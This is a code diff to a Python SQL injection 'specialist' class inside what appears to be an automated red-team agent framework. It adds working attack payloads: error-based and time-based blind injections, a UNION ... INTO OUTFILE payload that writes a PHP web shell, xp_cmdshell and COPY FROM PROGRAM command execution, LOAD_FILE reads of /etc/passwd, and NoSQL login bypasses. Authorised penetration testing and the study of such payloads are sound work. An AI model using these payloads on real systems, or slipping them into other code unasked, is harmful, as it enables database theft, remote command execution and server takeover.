@@ -13,6 +13,7 @@ import urllib.parse
 from agents.red_team.specialist_base import (
     SpecialistAgent, AttackContext, SpecialistResult, Payload
 )
+from engine.exploit_taxonomy import get_all_payloads
 
 
 class SQLiSpecialist(SpecialistAgent):
@@ -21,23 +22,21 @@ class SQLiSpecialist(SpecialistAgent):
     ATTACK_CLASS = 'sql_injection'
 
     AVAILABLE_ACTIONS = [
-        'union_select',         # UNION SELECT NULL--
-        'union_string_extract', # UNION SELECT username,password FROM users--
-        'blind_boolean',        # AND 1=1 / AND 1=2
-        'blind_time_mysql',     # AND SLEEP(5)--
-        'blind_time_postgres',  # AND pg_sleep(5)--
-        'error_based_mysql',    # extractvalue(1,concat(0x7e,version()))
-        'error_based_mssql',    # convert(int,@@version)
-        'stacked_query',        # ; SELECT * FROM users--
-        'comment_bypass',       # /*!50000 UNION*/ SELECT
-        'case_bypass',          # uNiOn SeLeCt
-        'space_bypass',         # UNION/**/SELECT
-        'hex_encode',           # 0x61646d696e
-        'probe_dbms',           # identify MySQL vs Postgres vs MSSQL
-        'probe_columns',        # ORDER BY N to find column count
+        'union_select', 'union_string_extract', 'blind_boolean',
+        'blind_time_mysql', 'blind_time_postgres', 'blind_time_mssql',
+        'error_based_mysql', 'error_based_mssql', 'error_extractvalue',
+        'error_updatexml',
+        'stacked_query', 'comment_bypass', 'case_bypass', 'space_bypass',
+        'hex_encode', 'probe_dbms', 'probe_columns',
+        # RCE escalation
+        'outfile_webshell', 'xp_cmdshell', 'copy_program', 'load_file',
+        # NoSQL
+        'nosql_mongo', 'nosql_operator',
+        # ORM
+        'orm_hql',
     ]
 
-    SEED_PAYLOADS = [
+    SEED_PAYLOADS = get_all_payloads('sqli')[:30] or [
         "' OR '1'='1", "1 UNION SELECT NULL--", "' AND 1=1--",
         "' AND SLEEP(5)--", "1; SELECT 1--", "' ORDER BY 10--",
         "1 UNION SELECT NULL,NULL--", "' OR 1=1#",
@@ -58,6 +57,17 @@ class SQLiSpecialist(SpecialistAgent):
         'hex_encode': "' UNION SELECT 0x61646d696e--",
         'probe_dbms': "' AND 1=1; SELECT version()--",
         'probe_columns': "' ORDER BY 10--",
+        # Extended from taxonomy
+        'error_extractvalue': "' AND extractvalue(1,concat(0x7e,version()))--",
+        'error_updatexml': "' AND updatexml(1,concat(0x7e,version()),1)--",
+        'blind_time_mssql': "'; WAITFOR DELAY '0:0:5'--",
+        'outfile_webshell': "' UNION SELECT '<?php system($_GET[\"c\"]); ?>' INTO OUTFILE '/var/www/html/shell.php'--",
+        'xp_cmdshell': "'; EXEC xp_cmdshell 'whoami'--",
+        'copy_program': "'; COPY ares FROM PROGRAM 'id'--",
+        'load_file': "' UNION SELECT LOAD_FILE('/etc/passwd')--",
+        'nosql_mongo': '{"$gt": ""}',
+        'nosql_operator': '{"username": {"$ne": null}, "password": {"$ne": null}}',
+        'orm_hql': "admin' AND SUBSTRING(password,1,1)='a'--",
     }
 
     def get_specialist_state_key(self, ctx: AttackContext) -> str:
